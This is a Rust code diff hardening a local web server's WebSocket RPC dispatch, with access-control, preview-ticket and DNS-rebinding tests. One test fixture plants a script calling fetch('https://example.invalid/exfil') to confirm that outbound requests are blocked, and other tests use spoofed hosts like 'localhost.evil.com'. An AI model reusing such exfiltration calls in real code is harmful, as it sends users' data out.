@@ -784,10 +1233,15 @@ async fn handle_ws(mut socket: WebSocket, state: WebState) {
             incoming = socket.recv() => {
                 match incoming {
                     Some(Ok(Message::Text(text))) => {
-                        #[cfg(unix)]
                         if let Some(view) = &view && text.len() <= 4096
                             && let Ok(receipt) = serde_json::from_str::<PreviewReceipt>(&text)
                             && view.previews.receive_receipt(&view.id, receipt)
+                        {
+                            continue;
+                        }
+                        if let Some(view) = &view && text.len() <= 131_072
+                            && let Ok(reply) = serde_json::from_str::<PreviewUiReply>(&text)
+                            && view.previews.receive_ui_reply(&view.id, reply)
                         {
                             continue;
                         }
@@ -803,30 +1257,37 @@ async fn handle_ws(mut socket: WebSocket, state: WebState) {
                             continue;
                         }
                         if let Ok(req) = serde_json::from_str::<WsCallFrame>(&text) {
-                            let started = view.as_ref().map(|_| Instant::now());
-                            let (reply, outcome) = dispatch_ws_call(&state, &req).await;
-                            if let (Some(view), Some(started)) = (&view, started) {
-                                let authored = req
-                                    .copy_id
-                                    .as_deref()
-                                    .filter(|s| !s.is_empty())
-                                    .and_then(|block| {
-                                        let shell = state.ctx.shell.lock().unwrap();
-                                        block_path(&shell.active_layout().root, block)
-                                            .map(|(key, _)| key)
-                                    });
-                                record_ws_call(
-                                    authored.as_deref(),
-                                    &view.obs,
-                                    &view.id,
-                                    &req,
-                                    outcome,
-                                    started.elapsed(),
-                                );
-                            }
-                            if socket.send(Message::Text(reply.to_string().into())).await.is_err() {
-                                break;
-                            }
+                            let state = state.clone();
+                            let reply_tx = reply_tx.clone();
+                            let rpc_sem = Arc::clone(&rpc_sem);
+                            let obs_info = view.as_ref().map(|v| (v.id.clone(), v.obs.clone()));
+                            tokio::spawn(async move {
+                                let Ok(_permit) = rpc_sem.acquire_owned().await else {
+                                    return;
+                                };
+                                let started = obs_info.as_ref().map(|_| Instant::now());
+                                let (reply, outcome) = dispatch_ws_call(&state, &req).await;
+                                if let (Some((view_id, obs)), Some(started)) = (obs_info, started) {
+                                    let authored = req
+                                        .copy_id
+                                        .as_deref()
+                                        .filter(|s| !s.is_empty())
+                                        .and_then(|block| {
+                                            let shell = state.ctx.shell.lock().unwrap();
+                                            block_path(&shell.active_layout().root, block)
+                                                .map(|(key, _)| key)
+                                        });
+                                    record_ws_call(
+                                        authored.as_deref(),
+                                        &obs,
+                                        &view_id,
+                                        &req,
+                                        outcome,
+                                        started.elapsed(),
+                                    );
+                                }
+                                let _ = reply_tx.send(reply.to_string()).await;
+                            });
                         }
                     }
                     Some(Ok(Message::Close(_))) | None => break,
@@ -883,6 +1344,8 @@ async fn send_full_state(socket: &mut WebSocket, ctx: &PlatformContext) -> Resul
     Ok(())
 }
 
+const MAX_COPY_STORAGES: usize = 128;
+
 fn get_or_open_copy_storage(
     state: &WebState,
     mod_key: &str,
@@ -892,6 +1355,11 @@ fn get_or_open_copy_storage(
     let mut map = state.copy_storages.lock().unwrap();
     if let Some(existing) = map.get(&cache_key) {
         return Ok(Arc::clone(existing));
+    }
+    if map.len() >= MAX_COPY_STORAGES
+        && let Some(evict_key) = map.keys().next().cloned()
+    {
+        map.remove(&evict_key);
     }
     let storage = CopyStorage::open(&state.ctx.data_dir, mod_key, &json!({ "copyId": copy_key }))?;
     let arc = Arc::new(Mutex::new(storage));
@@ -923,9 +1391,22 @@ fn record_ws_call(
 }
 
 async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCallOutcome) {
-    // 1. 服务端能力白名单二次校验（来自 Mod 自身的 mod.json capabilities）
-    if let Some(mod_key) = req.mod_key.as_deref().filter(|s| !s.is_empty()) {
-        match state.mods.allowed_methods_for(mod_key).await {
+    // 1. 服务端能力白名单二次校验（来自 Mod 自身的 mod.json capabilities）；
+    //    无 mod_key 的顶层壳层仅允许 v1.command.run，空字符串 mod_key 一律拒绝。
+    let mut redact_agent_count = false;
+    let allowed_methods: Vec<String> = match req.mod_key.as_deref() {
+        Some(raw) if raw.trim().is_empty() => {
+            return (
+                json!({
+                    "type": "nsh:host:reply",
+                    "callId": req.call_id,
+                    "ok": false,
+                    "error": "ERR_ACCESS_DENIED: empty modKey is not allowed",
+                }),
+                HostCallOutcome::Denied,
+            );
+        }
+        Some(mod_key) => match state.mods.allowed_methods_for(mod_key).await {
             Ok(allowed) => {
                 if !is_host_method_allowed(&req.method, &allowed) {
                     return (
@@ -938,6 +1419,12 @@ async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCa
                         HostCallOutcome::Denied,
                     );
                 }
+                if req.method == host_methods::AGENT_ACTIVE_GET
+                    && uses_redacted_agent_projection(&allowed)
+                {
+                    redact_agent_count = true;
+                }
+                allowed
             }
             Err(err) => {
                 return (
@@ -950,7 +1437,46 @@ async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCa
                     HostCallOutcome::Failed,
                 );
             }
+        },
+        None => {
+            if req.method != host_methods::COMMAND_RUN {
+                return (
+                    json!({
+                        "type": "nsh:host:reply",
+                        "callId": req.call_id,
+                        "ok": false,
+                        "error": format!("ERR_ACCESS_DENIED: `{}` requires a valid modKey", req.method),
+                    }),
+                    HostCallOutcome::Denied,
+                );
+            }
+            vec![host_methods::COMMAND_RUN.to_string()]
         }
+    };
+
+    // 1.5 只读 DevTools Frame 专用面板总览（不注册到 HostRegistry，仅限内置 `frame/devtools` 调用）
+    if req.method == "v1.devtools.panel.get" {
+        if req.mod_key.as_deref() != Some("frame/devtools") {
+            return (
+                json!({
+                    "type": "nsh:host:reply",
+                    "callId": req.call_id,
+                    "ok": false,
+                    "error": "ERR_ACCESS_DENIED: `v1.devtools.panel.get` is restricted to built-in frame/devtools",
+                }),
+                HostCallOutcome::Denied,
+            );
+        }
+        let data = web_devtools_panel_snapshot(state);
+        return (
+            json!({
+                "type": "nsh:host:reply",
+                "callId": req.call_id,
+                "ok": true,
+                "data": data,
+            }),
+            HostCallOutcome::Ok,
+        );
     }
 
     // 2. 副本级运行时能力（v1.snapshot.read / v1.storage.*），与 Desktop bridge 齐平
@@ -973,21 +1499,36 @@ async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCa
                 HostCallOutcome::Failed,
             );
         }
-        let val = state
+        let raw = state
             .ctx
             .snapshots
             .lock()
             .unwrap()
             .read(CopyId(fnv1a64(copy_key.as_bytes())), topic);
-        return (
-            json!({
-                "type": "nsh:host:reply",
-                "callId": req.call_id,
-                "ok": true,
-                "data": val,
-            }),
-            HostCallOutcome::Ok,
-        );
+        match authorize_snapshot_topic(topic, &allowed_methods, raw) {
+            Ok(val) => {
+                return (
+                    json!({
+                        "type": "nsh:host:reply",
+                        "callId": req.call_id,
+                        "ok": true,
+                        "data": val,
+                    }),
+                    HostCallOutcome::Ok,
+                );
+            }
+            Err(err) => {
+                return (
+                    json!({
+                        "type": "nsh:host:reply",
+                        "callId": req.call_id,
+                        "ok": false,
+                        "error": err.to_string(),
+                    }),
+                    HostCallOutcome::Denied,
+                );
+            }
+        }
     }
 
     if matches!(
@@ -1039,15 +1580,22 @@ async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCa
 
     // 3. 共享 HostRegistry RPC 透传
     match state.ctx.registry.call(&req.method, req.data.clone()).await {
-        Ok(data) => (
-            json!({
-                "type": "nsh:host:reply",
-                "callId": req.call_id,
-                "ok": true,
-                "data": data,
-            }),
-            HostCallOutcome::Ok,
-        ),
+        Ok(data) => {
+            let data = if redact_agent_count {
+                project_agent_session_count(&data)
+            } else {
+                data
+            };
+            (
+                json!({
+                    "type": "nsh:host:reply",
+                    "callId": req.call_id,
+                    "ok": true,
+                    "data": data,
+                }),
+                HostCallOutcome::Ok,
+            )
+        }
         Err(error) => (
             json!({
                 "type": "nsh:host:reply",
@@ -1058,6 +1606,61 @@ async fn dispatch_ws_call(state: &WebState, req: &WsCallFrame) -> (Value, HostCa
             HostCallOutcome::Failed,
         ),
     }
+}
+
+fn web_devtools_panel_snapshot(state: &WebState) -> Value {
+    if let Some(dev) = &state.dev {
+        return dev.shared.panel_snapshot();
+    }
+    let (active, available, has_error, last_error, authored, effective) = {
+        let shell = state.ctx.shell.lock().unwrap();
+        let mut names: Vec<String> = shell.layouts.keys().cloned().collect();
+        names.sort();
+        (
+            shell.active_layout_name.clone(),
+            names,
+            shell.last_error.is_some(),
+            shell.last_error.clone(),
+            shell.active_layout().root.clone(),
+            shell.effective_layout().root.clone(),
+        )
+    };
+    let absolute = |path: &Path| std::path::absolute(path).ok();
+    json!({
+        "enabled": false,
+        "runtime": {
+            "instanceId": Value::Null,
+            "hostPlatform": "web",
+            "mode": if state.ctx.dev_defaults { "defaults" } else { "user" },
+            "version": env!("CARGO_PKG_VERSION"),
+            "views": [],
+            "modules": state.ctx.registry.module_names(),
+            "registeredHostMethodsCount": state.ctx.registry.method_names().len(),
+            "paths": {
+                "config": absolute(&state.ctx.config_dir),
+                "mods": absolute(&state.ctx.user_mods_dir),
+                "frame": absolute(&state.ctx.user_frame_dir),
+                "sdk": absolute(&state.ctx.config_dir.join("ewe.d.ts")),
+            },
+        },
+        "mods": [],
+        "layout": {
+            "active": active,
+            "available": available,
+            "hasError": has_error,
+            "lastError": last_error,
+            "authored": authored,
+            "effective": effective,
+        },
+        "console": {
+            "diagnostics": [],
+            "events": [],
+            "totalDiagnostics": 0,
+            "totalEvents": 0,
+        },
+        "previews": [],
+        "tests": [],
+    })
 }
 
 #[cfg(test)]
@@ -1172,5 +1775,579 @@ mod tests {
         assert!(!serialized.contains("do-not-log"));
         assert!(!serialized.contains("secret-call-id"));
         assert!(!serialized.contains("v1.unlisted.secret"));
+    }
+
+    #[tokio::test]
+    async fn devtools_panel_rpc_is_restricted_to_builtin_frame() {
+        use ewe_core::{
+            agent::AgentManager,
+            bot::BotStore,
+            bridge::{BridgeMode, ConnectionSnapshot},
+            copy_store::CopyCommandRouter,
+            host::HostRegistry,
+            project::ProjectStore,
+            snapshot::LiveSnapshotStore,
+            terminal::TerminalManager,
+        };
+        use ewe_shell::{engine::ShellEngine, paths::EwePaths};
+
+        let root =
+            std::env::temp_dir().join(format!("ewe-web-devtools-panel-test-{}", ulid::Ulid::new()));
+        let config_dir = root.join("config");
+        let data_dir = root.join("data");
+        let state_dir = root.join("state");
+        let cache_dir = root.join("cache");
+        let defaults_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+            .join("..")
+            .join("..")
+            .join("defaults");
+        fs::create_dir_all(config_dir.join("layouts")).unwrap();
+        fs::create_dir_all(&data_dir).unwrap();
+        fs::create_dir_all(&state_dir).unwrap();
+        fs::create_dir_all(&cache_dir).unwrap();
+        fs::write(
+            config_dir.join("layouts/main.json"),
+            include_str!("../../../../defaults/layouts/main.json"),
+        )
+        .unwrap();
+
+        let paths = EwePaths {
+            config_dir: config_dir.clone(),
+            data_dir: data_dir.clone(),
+            state_dir: state_dir.clone(),
+            cache_dir: cache_dir.clone(),
+        };
+        let snapshots = Arc::new(Mutex::new(LiveSnapshotStore::new()));
+        let shell = Arc::new(Mutex::new(
+            ShellEngine::load_from_paths(
+                &config_dir,
+                &state_dir,
+                &defaults_dir.join("frame"),
+                snapshots.clone(),
+            )
+            .unwrap(),
+        ));
+        let (state_tx, _) = tokio::sync::broadcast::channel(8);
+        let ctx = PlatformContext {
+            shell,
+            snapshots,
+            command_router: Arc::new(Mutex::new(CopyCommandRouter::new())),
+            projects: Arc::new(Mutex::new(ProjectStore::new())),
+            bots: Arc::new(Mutex::new(BotStore::new())),
+            terminals: Arc::new(Mutex::new(TerminalManager::new())),
+            agents: Arc::new(Mutex::new(AgentManager::new())),
+            connection: Arc::new(Mutex::new(ConnectionSnapshot {
+                mode: BridgeMode::LocalOnly,
+                connection_mode: None,
+                cloud_url: None,
+                endpoint: String::new(),
+                machine_id: None,
+                worker_version: None,
+                worker_update_available: false,
+            })),
+            agent_profiles: Arc::new(Mutex::new(json!([]))),
+            registry: Arc::new(HostRegistry::new()),
+            paths,
+            dev_defaults: false,
+            config_dir: config_dir.clone(),
+            data_dir,
+            state_dir,
+            cache_dir: cache_dir.clone(),
+            user_mods_dir: defaults_dir.join("mods"),
+            user_frame_dir: defaults_dir.join("frame"),
+            state_tx,
+        };
+        let mods = WebModRegistry::new(
+            ctx.user_mods_dir.clone(),
+            ctx.user_frame_dir.clone(),
+            cache_dir,
+        );
+        let (runtime_ready_tx, _) = tokio::sync::broadcast::channel(4);
+        let state = WebState {
+            ctx,
+            mods,
+            web_dir: None,
+            bound_addr: None,
+            required_token: None,
+            copy_storages: Arc::new(Mutex::new(HashMap::new())),
+            runtime_ready_tx,
+            dev: None,
+        };
+
+        // 1. 普通 Mod 和无 mod_key 调用均被拒绝
+        let (reply_mod, outcome_mod) = dispatch_ws_call(
+            &state,
+            &call_frame("v1.devtools.panel.get", Some("chatbox"), Some("chatbox")),
+        )
+        .await;
+        assert_eq!(outcome_mod, HostCallOutcome::Denied);
+        assert_eq!(reply_mod["ok"], false);
+
+        let (reply_anon, outcome_anon) =
+            dispatch_ws_call(&state, &call_frame("v1.devtools.panel.get", None, None)).await;
+        assert_eq!(outcome_anon, HostCallOutcome::Denied);
+        assert_eq!(reply_anon["ok"], false);
+
+        // 2. 内置 frame/devtools 可读取只读总览（且不包含 token 等敏感字段）
+        let (reply_frame, outcome_frame) = dispatch_ws_call(
+            &state,
+            &call_frame(
+                "v1.devtools.panel.get",
+                Some("frame/devtools"),
+                Some("frame:devtools"),
+            ),
+        )
+        .await;
+        assert_eq!(outcome_frame, HostCallOutcome::Ok);
+        assert_eq!(reply_frame["ok"], true);
+        assert_eq!(reply_frame["data"]["enabled"], false);
+        assert_eq!(reply_frame["data"]["layout"]["active"], "main");
+        assert!(reply_frame["data"]["runtime"].is_object());
+        assert!(reply_frame["data"]["console"]["diagnostics"].is_array());
+        assert!(reply_frame["data"]["previews"].is_array());
+        assert!(reply_frame["data"]["tests"].is_array());
+        assert!(
+            !state
+                .ctx
+                .registry
+                .method_names()
+                .iter()
+                .any(|m| m.contains("devtools"))
+        );
+
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[tokio::test]
+    async fn standalone_preview_route_enforces_ticket_runtime_ready_and_cdp_fetch_isolation() {
+        use ewe_core::{
+            agent::AgentManager,
+            bot::BotStore,
+            bridge::{BridgeMode, ConnectionSnapshot},
+            copy_store::CopyCommandRouter,
+            host::HostRegistry,
+            project::ProjectStore,
+            snapshot::LiveSnapshotStore,
+            terminal::TerminalManager,
+        };
+        use ewe_shell::{engine::ShellEngine, paths::EwePaths};
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+        let root =
+            std::env::temp_dir().join(format!("ewe-standalone-preview-{}", ulid::Ulid::new()));
+        let config_dir = root.join("config");
+        let data_dir = root.join("data");
+        let state_dir = root.join("state");
+        let cache_dir = root.join("cache");
+        let web_dir = root.join("web");
+        fs::create_dir_all(config_dir.join("layouts")).unwrap();
+        fs::create_dir_all(&data_dir).unwrap();
+        fs::create_dir_all(&state_dir).unwrap();
+        fs::create_dir_all(&cache_dir).unwrap();
+        fs::create_dir_all(&web_dir).unwrap();
+        fs::write(
+            config_dir.join("layouts/main.json"),
+            include_str!("../../../../defaults/layouts/main.json"),
+        )
+        .unwrap();
+
+        let defaults_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../defaults");
+        let paths = EwePaths {
+            config_dir: config_dir.clone(),
+            data_dir: data_dir.clone(),
+            state_dir: state_dir.clone(),
+            cache_dir: cache_dir.clone(),
+        };
+        let snapshots = Arc::new(Mutex::new(LiveSnapshotStore::new()));
+        let shell = Arc::new(Mutex::new(
+            ShellEngine::load_from_paths(
+                &config_dir,
+                &state_dir,
+                &defaults_dir.join("frame"),
+                snapshots.clone(),
+            )
+            .unwrap(),
+        ));
+        let (state_tx, _) = tokio::sync::broadcast::channel(8);
+        let ctx = PlatformContext {
+            shell,
+            snapshots,
+            command_router: Arc::new(Mutex::new(CopyCommandRouter::new())),
+            projects: Arc::new(Mutex::new(ProjectStore::new())),
+            bots: Arc::new(Mutex::new(BotStore::new())),
+            terminals: Arc::new(Mutex::new(TerminalManager::new())),
+            agents: Arc::new(Mutex::new(AgentManager::new())),
+            connection: Arc::new(Mutex::new(ConnectionSnapshot {
+                mode: BridgeMode::LocalOnly,
+                connection_mode: None,
+                cloud_url: None,
+                endpoint: String::new(),
+                machine_id: None,
+                worker_version: None,
+                worker_update_available: false,
+            })),
+            agent_profiles: Arc::new(Mutex::new(json!([]))),
+            registry: Arc::new(HostRegistry::new()),
+            paths,
+            dev_defaults: false,
+            config_dir: config_dir.clone(),
+            data_dir,
+            state_dir,
+            cache_dir: cache_dir.clone(),
+            user_mods_dir: defaults_dir.join("mods"),
+            user_frame_dir: defaults_dir.join("frame"),
+            state_tx,
+        };
+
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        let shared =
+            ewe_devtools::start_shared(ctx.dev_context(), "web", Some(web_dir.clone())).unwrap();
+        let mods = WebModRegistry::with_observations(
+            ctx.user_mods_dir.clone(),
+            ctx.user_frame_dir.clone(),
+            cache_dir.clone(),
+            Some(shared.obs.clone()),
+        );
+        shared.attach_web(
+            mods.clone(),
+            Arc::new(WebRuntimeProbe),
+            Some(web_dir.clone()),
+            addr,
+        );
+        let dev = Some(DevWebState {
+            addr,
+            obs: shared.obs.clone(),
+            previews: shared.previews.clone(),
+            shared: shared.clone(),
+        });
+
+        let (runtime_ready_tx, _) = tokio::sync::broadcast::channel(4);
+        let state = WebState {
+            ctx,
+            mods,
+            web_dir: Some(web_dir.clone()),
+            bound_addr: Some(addr),
+            // 故意配置强生产令牌，验证独立预览路由不依赖生产 Token，同时 /api/state 仍受保护
+            required_token: Some("prod-secret-token".into()),
+            copy_storages: Arc::new(Mutex::new(HashMap::new())),
+            runtime_ready_tx,
+            dev,
+        };
+        let app = Router::new()
+            .route("/api/state", get(api_state))
+            .route("/nsh/nsh.wasm", get(serve_nsh_wasm))
+            .route("/nsh/nsh.js", get(serve_nsh_js))
+            .route("/nsh/browser/{file}", get(serve_nsh_browser_js))
+            .route("/__dev/preview.html", get(serve_dev_preview_html))
+            .route("/__dev/preview.bundle.js", get(serve_dev_preview_bundle))
+            .route("/__dev/preview.state", post(serve_dev_preview_state))
+            .route("/__dev/preview.cmd", get(serve_dev_preview_cmd))
+            .with_state(state);
+        let server_task = tokio::spawn(async move {
+            let _ = axum::serve(listener, app).await;
+        });
+
+        async fn http_get(addr: SocketAddr, host: &str, path: &str) -> (u16, String) {
+            let mut stream = tokio::net::TcpStream::connect(addr).await.unwrap();
+            let req = format!("GET {path} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n");
+            stream.write_all(req.as_bytes()).await.unwrap();
+            let mut buf = String::new();
+            stream.read_to_string(&mut buf).await.unwrap();
+            let status = buf
+                .lines()
+                .next()
+                .and_then(|l| l.split_whitespace().nth(1))
+                .and_then(|s| s.parse::<u16>().ok())
+                .unwrap_or(0);
+            (status, buf)
+        }
+
+        let payload = PreviewHub::build_standalone_payload(
+            "p-a2".into(),
+            "session-stats".into(),
+            "rev-a2".into(),
+            1,
+            json!({"host": ["v1.agent.active.get"]}),
+            "export const sentinel = 'bundle-ok';".into(),
+            "two-sessions",
+            "theme-dark",
+        )
+        .unwrap();
+        let mut handle = shared.previews.issue_standalone_ticket(payload).unwrap();
+        let ticket = handle.ticket;
+
+        // 1. 错误 Host 被拒绝（防 DNS rebinding），且不消费 ticket
+        let (bad_host_status, _) = http_get(
+            addr,
+            "evil.example:8080",
+            &format!("/__dev/preview.html?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(bad_host_status, 403);
+
+        // 2. 缺失运行时文件时返回 503 runtime_not_ready（且不消费 ticket）
+        let (not_ready_status, not_ready_body) = http_get(
+            addr,
+            &addr.to_string(),
+            &format!("/__dev/preview.html?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(not_ready_status, 503);
+        assert!(not_ready_body.contains("runtime_not_ready"));
+
+        // 3. 写入最小模拟 NSH 运行时目录后，无需生产 Token 即可一次性读取 HTML 与 bundle
+        let nsh_dir = web_dir.join("nsh");
+        fs::create_dir_all(nsh_dir.join("browser")).unwrap();
+        fs::write(nsh_dir.join("nsh.wasm"), b"\0asm").unwrap();
+        fs::write(
+            nsh_dir.join("nsh.js"),
+            "export async function createPlayer(root){ root.textContent = 'PREVIEW_MOUNTED'; return { hostEvent(){}, async runModule(){ fetch('/api/state').catch(()=>{}); fetch('https://example.invalid/exfil').catch(()=>{}); } }; }",
+        )
+        .unwrap();
+        for f in runtime_builder::OFFICIAL_BROWSER_JS_FILES {
+            fs::write(nsh_dir.join("browser").join(f), "").unwrap();
+        }
+
+        let (ok_html_status, ok_html_raw) = http_get(
+            addr,
+            &addr.to_string(),
+            &format!("/__dev/preview.html?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(ok_html_status, 200);
+        assert!(ok_html_raw.contains("cache-control: no-store"));
+        assert!(ok_html_raw.contains("content-security-policy:"));
+        assert!(ok_html_raw.contains("p-a2"));
+        assert!(!ok_html_raw.contains("prod-secret-token"));
+
+        // 重复使用同一 ticket 读取 HTML 被拒绝
+        let (reuse_html_status, _) = http_get(
+            addr,
+            &addr.to_string(),
+            &format!("/__dev/preview.html?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(reuse_html_status, 401);
+
+        // bundle 也可一次性读取，二次读取被拒绝
+        let (ok_js_status, ok_js_raw) = http_get(
+            addr,
+            &addr.to_string(),
+            &format!("/__dev/preview.bundle.js?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(ok_js_status, 200);
+        assert!(ok_js_raw.contains("bundle-ok"));
+
+        let (reuse_js_status, _) = http_get(
+            addr,
+            &addr.to_string(),
+            &format!("/__dev/preview.bundle.js?ticket={ticket}"),
+        )
+        .await;
+        assert_eq!(reuse_js_status, 401);
+
+        // /__dev/preview.state 一次性投递挂载终态，重复投递被拒绝
+        let mut post_stream = tokio::net::TcpStream::connect(addr).await.unwrap();
+        let body = r#"{"state":"mounted"}"#;
+        let post_req = format!(
+            "POST /__dev/preview.state?ticket={ticket} HTTP/1.1\r\nHost: {addr}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+            body.len()
+        );
+        post_stream.write_all(post_req.as_bytes()).await.unwrap();
+        let mut post_resp = String::new();
+        post_stream.read_to_string(&mut post_resp).await.unwrap();
+        assert!(post_resp.starts_with("HTTP/1.1 204"));
+        assert_eq!(handle.receipt_rx.try_recv().unwrap().state, "mounted");
+
+        let mut post_again = tokio::net::TcpStream::connect(addr).await.unwrap();
+        post_again.write_all(post_req.as_bytes()).await.unwrap();
+        let mut post_again_resp = String::new();
+        post_again
+            .read_to_string(&mut post_again_resp)
+            .await
+            .unwrap();
+        assert!(post_again_resp.starts_with("HTTP/1.1 401"));
+
+        // 4. 若本机有可用无头浏览器，通过 CDP 实际打开独立预览页，验证 Fetch.enable 拦截 /api/state 与外网
+        if let Some(binary) = ewe_devtools::headless::cdp::detect_browser() {
+            let payload_cdp = PreviewHub::build_standalone_payload(
+                "p-a2-cdp".into(),
+                "session-stats".into(),
+                "rev-a2-cdp".into(),
+                1,
+                json!({}),
+                "export default {};".into(),
+                "two-sessions",
+                "theme-dark",
+            )
+            .unwrap();
+            let ticket_cdp = shared
+                .previews
+                .issue_standalone_ticket(payload_cdp)
+                .unwrap()
+                .ticket;
+            let mgr = Arc::new(ewe_devtools::headless::cdp::CdpManager::new(
+                Some(binary),
+                ewe_devtools::headless::cdp::CdpTimeouts::default(),
+            ));
+            let page = mgr
+                .open_isolated_page(
+                    PreviewHub::standalone_fetch_policy(addr.port()),
+                    ewe_devtools::headless::cdp::Viewport {
+                        width: 360,
+                        height: 240,
+                        device_scale_factor: 1.0,
+                    },
+                )
+                .await
+                .unwrap();
+            page.navigate(&format!(
+                "http://127.0.0.1:{}/__dev/preview.html?ticket={ticket_cdp}",
+                addr.port()
+            ))
+            .await
+            .unwrap();
+            tokio::time::sleep(Duration::from_millis(250)).await;
+            let diags = page.diagnostics();
+            assert!(
+                diags
+                    .iter()
+                    .any(|d| d.source == "fetch" && d.message.contains("/api/state")),
+                "expected /api/state to be blocked by CDP Fetch policy, got {diags:?}"
+            );
+            assert!(
+                diags.iter().any(|d| {
+                    d.message.contains("example.invalid")
+                        && (d.source == "fetch"
+                            || (d.source == "log" && d.message.contains("Content Security Policy")))
+                }),
+                "expected external fetch to be blocked by CSP or CDP Fetch policy, got {diags:?}"
+            );
+            page.close().await.unwrap();
+            mgr.shutdown().await;
+        }
+
+        server_task.abort();
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[tokio::test]
+    async fn ws_dispatch_denies_unkeyed_privileged_calls_and_empty_mod_key() {
+        use ewe_core::{
+            agent::AgentManager,
+            bot::BotStore,
+            bridge::{BridgeMode, ConnectionSnapshot},
+            copy_store::CopyCommandRouter,
+            host::HostRegistry,
+            project::ProjectStore,
+            snapshot::LiveSnapshotStore,
+            terminal::TerminalManager,
+        };
+        use ewe_shell::{engine::ShellEngine, paths::EwePaths};
+
+        let root = std::env::temp_dir().join(format!("ewe-web-sec-{}", ulid::Ulid::new()));
+        let config_dir = root.join("config");
+        let data_dir = root.join("data");
+        let state_dir = root.join("state");
+        let cache_dir = root.join("cache");
+        let defaults_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../defaults");
+        fs::create_dir_all(config_dir.join("layouts")).unwrap();
+        fs::create_dir_all(&data_dir).unwrap();
+        fs::create_dir_all(&state_dir).unwrap();
+        fs::create_dir_all(&cache_dir).unwrap();
+        fs::write(
+            config_dir.join("layouts/main.json"),
+            include_str!("../../../../defaults/layouts/main.json"),
+        )
+        .unwrap();
+
+        let paths = EwePaths {
+            config_dir: config_dir.clone(),
+            data_dir: data_dir.clone(),
+            state_dir: state_dir.clone(),
+            cache_dir: cache_dir.clone(),
+        };
+        let snapshots = Arc::new(Mutex::new(LiveSnapshotStore::new()));
+        let shell = Arc::new(Mutex::new(
+            ShellEngine::load_from_paths(
+                &config_dir,
+                &state_dir,
+                &defaults_dir.join("frame"),
+                snapshots.clone(),
+            )
+            .unwrap(),
+        ));
+        let (state_tx, _) = tokio::sync::broadcast::channel(4);
+        let ctx = PlatformContext {
+            shell,
+            snapshots,
+            command_router: Arc::new(Mutex::new(CopyCommandRouter::new())),
+            projects: Arc::new(Mutex::new(ProjectStore::new())),
+            bots: Arc::new(Mutex::new(BotStore::new())),
+            terminals: Arc::new(Mutex::new(TerminalManager::new())),
+            agents: Arc::new(Mutex::new(AgentManager::new())),
+            connection: Arc::new(Mutex::new(ConnectionSnapshot {
+                mode: BridgeMode::LocalOnly,
+                connection_mode: None,
+                cloud_url: None,
+                endpoint: String::new(),
+                machine_id: None,
+                worker_version: None,
+                worker_update_available: false,
+            })),
+            agent_profiles: Arc::new(Mutex::new(json!([]))),
+            registry: Arc::new(HostRegistry::new()),
+            paths,
+            dev_defaults: false,
+            config_dir,
+            data_dir,
+            state_dir,
+            cache_dir: cache_dir.clone(),
+            user_mods_dir: defaults_dir.join("mods"),
+            user_frame_dir: defaults_dir.join("frame"),
+            state_tx,
+        };
+        let mods = WebModRegistry::new(
+            ctx.user_mods_dir.clone(),
+            ctx.user_frame_dir.clone(),
+            cache_dir,
+        );
+        let (runtime_ready_tx, _) = tokio::sync::broadcast::channel(4);
+        let state = WebState {
+            ctx,
+            mods,
+            web_dir: None,
+            bound_addr: Some(SocketAddr::from(([127, 0, 0, 1], 8080))),
+            required_token: None,
+            copy_storages: Arc::new(Mutex::new(HashMap::new())),
+            runtime_ready_tx,
+            dev: None,
+        };
+
+        // 无 modKey 不能调用终端/Agent 等特权方法
+        let (_, outcome) =
+            dispatch_ws_call(&state, &call_frame(host_methods::TERMINAL_RUN, None, None)).await;
+        assert_eq!(outcome, HostCallOutcome::Denied);
+
+        // 空字符串 modKey 一律拒绝（即使调用 v1.command.run）
+        let (_, empty_outcome) = dispatch_ws_call(
+            &state,
+            &call_frame(host_methods::COMMAND_RUN, Some(""), None),
+        )
+        .await;
+        assert_eq!(empty_outcome, HostCallOutcome::Denied);
+
+        // Host 校验拒绝非 loopback Host（防 DNS rebinding）
+        let mut bad_headers = HeaderMap::new();
+        bad_headers.insert(header::HOST, HeaderValue::from_static("localhost.evil.com:8080"));
+        assert!(!is_request_host_allowed(&state, &bad_headers));
+
+        let mut ok_headers = HeaderMap::new();
+        ok_headers.insert(header::HOST, HeaderValue::from_static("localhost:8080"));
+        assert!(is_request_host_allowed(&state, &ok_headers));
+
+        let _ = fs::remove_dir_all(&root);
     }
 }
